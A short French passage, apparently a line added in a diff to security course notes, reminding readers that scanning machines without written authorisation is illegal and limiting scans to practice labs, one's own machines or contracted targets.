+> **Rappel légal, non négociable :** scanner une machine sans autorisation écrite est illégal dans la plupart des pays. On ne scanne que les labos (TryHackMe, HackTheBox), ses propres machines, ou une cible couverte par un contrat signé.
 
 ---
 
